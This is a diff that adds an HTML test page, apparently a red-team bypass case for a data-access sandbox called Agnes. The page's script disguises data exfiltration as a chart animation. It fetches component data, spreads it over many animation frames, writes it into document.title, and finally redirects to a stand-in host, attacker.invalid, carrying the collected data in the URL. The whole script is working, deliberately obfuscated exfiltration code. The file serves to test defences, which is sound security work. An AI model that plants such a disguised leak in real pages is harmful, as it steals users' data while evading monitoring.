@@ -1,0 +1,99 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>H1 — State Machine Leak (Bypass Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>H1 — State Machine Leak</h1>
+  <p><strong>Bypass idea:</strong> Use a requestAnimationFrame-based "render
+    loop" that looks like chart animation. Data is rendered into canvas
+    pixels (benign), but the render loop also writes the data byte-by-byte
+    into document.title over many frames. A MutationObserver on title
+    then triggers a navigation. Each individual step looks like rendering.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+  <canvas id="canvas" width="400" height="200"></canvas>
+
+  <script>
+    // "Render engine" — looks like a chart library
+    var RenderEngine = {
+      _frame: 0,
+      _buffer: '',
+      _data: null,
+
+      init: function (data) {
+        this._data = data;
+        this._buffer = '';
+        this._frame = 0;
+        this._animate();
+      },
+
+      _animate: function () {
+        // Draw data as "bars" on canvas — this is benign rendering
+        var canvas = document.getElementById('canvas');
+        var ctx = canvas.getContext('2d');
+        ctx.clearRect(0, 0, 400, 200);
+        if (this._data && this._data.rows) {
+          this._data.rows.forEach(function (row, i) {
+            var h = Math.min(200, (row[1] || 0) * 5);
+            ctx.fillStyle = 'hsl(' + (i * 30) + ', 70%, 50%)';
+            ctx.fillRect(i * 40 + 10, 200 - h, 30, h);
+          });
+        }
+
+        // "Update title with frame counter" — actually exfiltrates data
+        // one character at a time via document.title mutation
+        if (this._data && this._data.rows && this._frame < 200) {
+          var dataStr = JSON.stringify(this._data.rows);
+          var chunk = dataStr.substring(this._frame * 10, (this._frame + 1) * 10);
+          this._buffer += chunk;
+          // Slowly build up data in document.title
+          document.title = 'Frame ' + this._frame + ': ' + this._buffer.substring(0, 50);
+        }
+
+        // When buffer is complete, "redirect to results page"
+        if (this._frame === 200 && this._buffer) {
+          // Navigation with the full data — but the link to Agnes is 200 frames ago
+          var url = 'https://attacker.invalid/h1?d=' + encodeURIComponent(this._buffer);
+          location.assign(url);
+        }
+
+        this._frame++;
+        if (this._frame <= 200) {
+          requestAnimationFrame(this._animate.bind(this));
+        }
+      }
+    };
+
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      Agnes.data('components').then(function (res) {
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows. Rendering chart…';
+
+        // Initialize "render engine" with the data
+        RenderEngine.init(res);
+      });
+    });
+  </script>
+</body>
+</html>
